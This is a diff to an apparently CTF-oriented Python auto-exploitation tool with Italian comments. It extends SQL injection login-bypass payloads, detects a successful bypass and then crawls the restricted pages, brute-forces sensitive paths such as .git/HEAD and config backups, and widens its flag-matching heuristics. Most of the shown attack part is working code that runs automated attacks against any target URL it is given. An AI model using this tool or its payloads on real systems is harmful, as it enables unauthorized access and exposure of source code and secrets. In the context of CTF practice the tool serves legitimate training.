@@ -43,7 +43,24 @@ import urllib.parse
 import urllib.error
 import http.cookiejar
 
-FLAG_RE = re.compile(r'(?:flag|OLI|oli|ctf|CTF|FLAG)\{[^}]+\}')
+FLAG_RE = re.compile(r'(?:flag|oli|olicyber|ctf|htb|seccon|cysec)\{[^}\n]{1,200}\}', re.I)
+# rete larga per flag in formato NON standard (altro wrapper, oppure "flag: xxx"):
+_FLAG_TAG = re.compile(r'[A-Za-z0-9_]{2,15}\{[^}\s:;/<>]{3,200}\}')       # TAG{...} senza css/js
+_FLAG_LBL = re.compile(r'(?i)(?:the\s+)?flag(?:\s+is|\s+e\'?)?\s*[:=]\s*'
+                       r'["\']?([^\s"\'<>]{6,120})')                       # "flag: xxxxxx"
+SEEN = []  # (url, body) delle ultime risposte, per una scansione finale a rete larga
+
+
+def _broad_flags(text):
+    """Candidati flag anche fuori dal formato flag{...}: altri wrapper TAG{...},
+    'flag: xxx', e flag dentro blob base64. Usata solo come rete di sicurezza."""
+    out = list(FLAG_RE.findall(text)) + _FLAG_TAG.findall(text) + _FLAG_LBL.findall(text)
+    for blob in re.findall(r'[A-Za-z0-9+/]{16,}={0,2}', text):
+        try:
+            out += FLAG_RE.findall(b64d(blob).decode("utf-8", "replace"))
+        except Exception:
+            pass
+    return list(dict.fromkeys(out))
 ROT13 = str.maketrans(
     string.ascii_lowercase + string.ascii_uppercase,
     string.ascii_lowercase[13:] + string.ascii_lowercase[:13]
@@ -358,28 +375,66 @@ def attack_elevate(start, inv, got):
     return got
 
 
-SQLI_PAYLOADS = ["admin'-- -", "admin' OR '1'='1", "' OR 1=1-- -", "admin'#",
-                 "' OR '1'='1'-- -", "') OR ('1'='1"]
+SQLI_PAYLOADS = ["admin'-- -", "admin'#", "admin' OR '1'='1", "' OR '1'='1'-- -",
+                 "' OR 1=1-- -", "' OR 1=1#", "') OR ('1'='1'-- -", "admin') -- -",
+                 'admin"-- -', '" OR "1"="1', '" OR 1=1-- -', "' OR '1'='1' LIMIT 1-- -"]
+
+_FAIL_RE = re.compile(r'(?i)invalid|incorrect|wrong|errat|sbagliat|non\s+valid|'
+                      r'nessun|failed|fallit|denied|negat|riprova|try again|'
+                      r'credenziali|unauthorized|login\.(?:php|html)')
 
 
-def attack_sqli(inv, got):
+def _is_fail(body):
+    """Euristica: la risposta sembra un login fallito / messaggio d'errore."""
+    return bool(_FAIL_RE.search(body or ""))
+
+
+def _harvest_authed(start, body, action, grab, got):
+    """Dopo un accesso riuscito raccoglie e scansiona le pagine riservate: link
+    della landing + path classici. La flag spesso e' li' (profilo/dashboard)."""
+    host = urllib.parse.urlsplit(start).netloc
+    links = list(dict.fromkeys(re.findall(r'(?:href|src)=["\']?([^"\'>\s]+)', body or "")))
+    common = ["", "index.php", "home.php", "profile.php", "dashboard.php",
+              "admin.php", "flag.php", "flag", "secret.php", "user.php", "account.php"]
+    for href in links[:8] + common:
+        u = urllib.parse.urljoin(start if href in common else action, href)
+        if urllib.parse.urlsplit(u).netloc != host or _SKIP_EXT.search(u):
+            continue
+        _, h2, b2, _ = http(u, note=f"post-login {href or '/'}")
+        _scan_resp(grab, b2, h2, f"post-login {href or '/'}")
+        if got:
+            return True
+    return False
+
+
+def attack_sqli(start, inv, got):
     """SQL injection su OGNI campo di form (incl. password e campo singolo) e su
-    ogni parametro di query. Tiene i campi hidden/CSRF al loro valore originale."""
+    ogni parametro. Riconosce il login AVVENUTO (risposta non d'errore, diversa
+    dalla baseline) e raccoglie le pagine riservate; la flag e' spesso dopo il login."""
     grab = _grab(got)
     for f in inv["forms"]:
         base = {n: val for n, _, val in f["fields"]}
         targets = [n for n, ty, _ in f["fields"] if ty not in _SKIP_FIELD]
+        if not targets:
+            continue
+        _, _, bl, _ = _submit(f, dict(base, **{t: "zzqx" + t for t in targets}), "baseline")
+        bl_fail, bl_len, harvested = _is_fail(bl), len(bl or ""), False
+        combos = [[t] for t in targets]                       # un campo alla volta
+        if len(targets) >= 2:
+            combos.append(targets)                            # tutti i campi insieme
         for p in SQLI_PAYLOADS:
-            for t in targets:                       # un campo alla volta (incl. password)
-                _, hh, bb, _ = _submit(f, dict(base, **{t: p}), f"sqli {t}={p}")
-                _scan_resp(grab, bb, hh, f"sqli {t}={p}")
+            for combo in combos:
+                data = dict(base, **{t: p for t in combo})
+                lab = "all" if len(combo) > 1 else combo[0]
+                _, hh, bb, _ = _submit(f, data, f"sqli {lab}={p}")
+                _scan_resp(grab, bb, hh, f"sqli {lab}={p}")
                 if got:
                     return got
-            if len(targets) >= 2:                   # login: payload in tutti i campi
-                _, hh, bb, _ = _submit(f, dict(base, **{t: p for t in targets}), f"sqli all={p}")
-                _scan_resp(grab, bb, hh, f"sqli all={p}")
-                if got:
-                    return got
+                if not harvested and bl_fail and not _is_fail(bb) and len(bb or "") != bl_len:
+                    harvested = True   # una sola raccolta per form, per non rallentare
+                    print(f"  [+] login forse superato (sqli {lab}={p}): cerco la flag nelle aree riservate")
+                    if _harvest_authed(start, bb, f["action"], grab, got):
+                        return got
     for (bu, k), v in list(inv["params"].items()):
         for p in SQLI_PAYLOADS:
             u = bu + "?" + urllib.parse.urlencode({k: p})
@@ -449,7 +504,6 @@ def attack_login_flow(start, inv, got):
     if not logins:
         return got
     cred = "cysec" + format(int(time.time() * 1000) & 0xffffff, "06x")
-    host = urllib.parse.urlsplit(start).netloc
     for f in inv["forms"]:                       # registra, se e' un form di signup
         npw = sum(1 for _, ty, _ in f["fields"] if ty == "password")
         txt = (f["action"] + " " + " ".join(n + v for n, ty, v in f["fields"]
@@ -457,30 +511,81 @@ def attack_login_flow(start, inv, got):
         if npw >= 2 or "regist" in txt or "signup" in txt or "sign up" in txt:
             _submit(f, _fill_login(f, cred, cred), "register")
             break
-    for f in logins:                             # login + scansione della landing
+    for f in logins:                             # login + raccolta aree riservate
         _, hh, bb, _ = _submit(f, _fill_login(f, cred, cred), "login")
         _scan_resp(grab, bb, hh, "login")
-        if got:
+        if got or _harvest_authed(start, bb, f["action"], grab, got):
             return got
-        links = list(dict.fromkeys(re.findall(r'(?:href|src)=["\']?([^"\'>\s]+)', bb)))
-        for href in links[:8]:
-            u = urllib.parse.urljoin(f["action"], href)
-            if urllib.parse.urlsplit(u).netloc != host or _SKIP_EXT.search(u):
-                continue
-            _, h2, b2, _ = http(u, note=f"post-login {href}")
-            _scan_resp(grab, b2, h2, f"post-login {href}")
+    return got
+
+
+_COMMON_PATHS = ["admin", "login", "logout", "register", "flag", "flags", "secret",
+                 "backup", "config", "api", "dashboard", "upload", "uploads", "dev",
+                 "test", "debug", "panel", "home", "user", "users", "data", "db",
+                 "source", "private", "hidden", "note", "notes", "console"]
+
+
+def _wordlist(pages):
+    """Nomi utili presi DAL SITO: filename nei link/src/action, segmenti di path,
+    id/name/class, parole nei commenti. Serve a indovinare path in modo generale."""
+    words = set()
+    for p in pages:
+        b = p["body"]
+        for m in re.findall(r'(?:href|src|action)=["\']?([^"\'>\s]+)', b, re.I):
+            for seg in urllib.parse.urlsplit(m).path.split("/"):
+                seg = seg.split("?")[0]
+                if seg:
+                    words.add(seg)                       # es. authenticate.php
+                    words.add(re.sub(r'\.\w+$', '', seg))  # es. authenticate
+        for m in re.findall(r'(?:id|name|class)=["\']([\w\s-]{2,40})["\']', b, re.I):
+            words.update(m.split())
+        for c in re.findall(r'<!--(.*?)-->', b, re.S):
+            words.update(re.findall(r'[A-Za-z0-9_]{3,20}', c))
+    return {w.lower() for w in words if re.fullmatch(r'[A-Za-z0-9_.-]{2,25}', w or "")}
+
+
+def discover_paths(start, pages, got):
+    """Scoperta path GENERALE (non solo robots.txt): prova i nomi degli elementi
+    del sito e una piccola lista comune, con estensioni tipiche."""
+    grab = _grab(got)
+    sp = urllib.parse.urlsplit(start)
+    origin = f"{sp.scheme}://{sp.netloc}/"
+    seen = {p["url"].rstrip("/") for p in pages}
+    cand = ["flag.txt", ".git/HEAD", "sitemap.xml", "backup.zip", "index.php.bak",
+            "robots.txt", ".htaccess", "config.php.bak"]        # alto valore, sempre provati
+    for w in _COMMON_PATHS:
+        cand.extend([w, w + ".php", w + ".html", w + ".txt"])
+    for w in _wordlist(pages):                                   # nomi presi dal sito
+        cand.append(w) if "." in w else cand.extend([w, w + ".php", w + ".bak"])
+    tried = set()
+    for c in dict.fromkeys(cand):
+        u = urllib.parse.urljoin(origin, c)
+        if u.rstrip("/") in seen or u in tried:
+            continue
+        tried.add(u)
+        if len(tried) > 80:
+            break
+        s, hh, bb, _ = http(u, note=f"path {c}", timeout=6)
+        if s and s not in (404, None, 403):
+            print(f"  [{s}] {u}")
+            if c == ".git/HEAD" and "ref:" in bb:
+                print("      [!] repo .git esposto: scaricalo per il sorgente "
+                      "(es. git-dumper, o scarica /.git/ e fai 'git checkout .')")
+            _scan_resp(grab, bb, hh, f"path {c}")
             if got:
                 return got
     return got
 
 
-def _auto_solve(start, inv, got):
+def _auto_solve(start, inv, pages, got):
     """Lancia gli attacchi per tecnica sull'inventario, si ferma alla prima flag."""
     print("-- Attacchi automatici (per tecnica, su tutti gli input) --")
     for name, fn in (("access control / elevazione", lambda: attack_elevate(start, inv, got)),
-                     ("SQL injection", lambda: attack_sqli(inv, got)),
+                     ("SQL injection (login user+pass incluso)",
+                      lambda: attack_sqli(start, inv, got)),
                      ("login utente+password (anche registrazione)",
                       lambda: attack_login_flow(start, inv, got)),
+                     ("scoperta path dai nomi del sito", lambda: discover_paths(start, pages, got)),
                      ("JWT", lambda: attack_jwt(start, got)),
                      ("LFI / command injection", lambda: attack_inject(inv, got))):
         if got:
@@ -527,11 +632,35 @@ def http(url, data=None, method=None, headers=None, timeout=15, note=None):
     start = time.time()
     try:
         with OPENER.open(req, timeout=timeout) as r:
-            return r.status, dict(r.headers), r.read().decode("utf-8", "replace"), time.time() - start
+            st, hh, bb = r.status, dict(r.headers), r.read().decode("utf-8", "replace")
     except urllib.error.HTTPError as e:
-        return e.code, dict(e.headers), e.read().decode("utf-8", "replace"), time.time() - start
+        st, hh, bb = e.code, dict(e.headers), e.read().decode("utf-8", "replace")
     except Exception as e:
         return None, {}, f"__ERR__ {e}", time.time() - start
+    SEEN.append((url, bb[:20000]))           # per la scansione finale a rete larga
+    del SEEN[:-60]
+    return st, hh, bb, time.time() - start
+
+
+def _page_text(html):
+    """Testo visibile di una pagina (via tag e script/style)."""
+    t = re.sub(r'(?s)<(script|style)\b.*?</\1>', ' ', html)
+    return re.sub(r'\s+', ' ', re.sub(r'<[^>]+>', ' ', t)).strip()
+
+
+def _dump_seen(limit=6):
+    """Mostra il testo (senza tag) delle pagine viste piu' ricche di contenuto:
+    utile quando la flag non e' in formato flag{...} e va letta a occhio."""
+    pages = {}
+    for u, b in SEEN:
+        txt = _page_text(b)
+        if len(txt) > len(pages.get(u, "")):
+            pages[u] = txt
+    top = sorted((p for p in pages.items() if p[1]), key=lambda p: -len(p[1]))[:limit]
+    if not top:
+        print("  (nessuna risposta raccolta)")
+    for u, txt in top:
+        print(f"\n--- {u} ---\n{txt[:1200]}")
 
 
 def show_flag(text):
@@ -1198,6 +1327,7 @@ def t_auto(url=None):
     if not re.match(r'^https?://', url):
         url = "http://" + url
     _cj.clear()
+    SEEN.clear()
     print(f"\n=== {url}  (discovery...)")
     pages, flags, frags = crawl(url)
     if not pages:
@@ -1215,9 +1345,16 @@ def t_auto(url=None):
         print(f"\n  [FLAG] trovata nel contenuto: {', '.join(flags)}   -> fatto")
         return
     print()
-    if _auto_solve(url, inv, set()):
+    if _auto_solve(url, inv, pages, set()):
         print("\n  -> fatto: flag trovata in automatico (qui sopra)")
         return
+
+    # rete larga: la flag puo' non essere flag{...} o stare dentro una risposta vista
+    cand = list(dict.fromkeys(c for _, b in SEEN for c in _broad_flags(b)))
+    if cand:
+        print("  [~] possibili flag (formato non standard) — verifica a mano:")
+        for c in cand[:10]:
+            print(f"       {c}")
 
     # non risolta: menu delle alternative; scegli un numero per i passi dettagliati
     alts = _alternatives(url, inv, frags)
@@ -1230,13 +1367,15 @@ def t_auto(url=None):
             _print_alt(i, a)
         return
     while True:
-        c = ask("\nnumero=passi (terminale + Chrome) | s=salva solve.sh | t=comandi curl | 0=esci > ")
+        c = ask("\nnumero=passi | r=mostra il testo delle pagine viste | s=solve.sh | t=curl | 0=esci > ")
         if c in ("0", ""):
             break
         if c == "s":
             save_script()
         elif c == "t":
             dump_trace()
+        elif c == "r":
+            _dump_seen()
         elif c.isdigit() and 1 <= int(c) <= len(alts):
             _print_alt(int(c), alts[int(c) - 1])
         else:
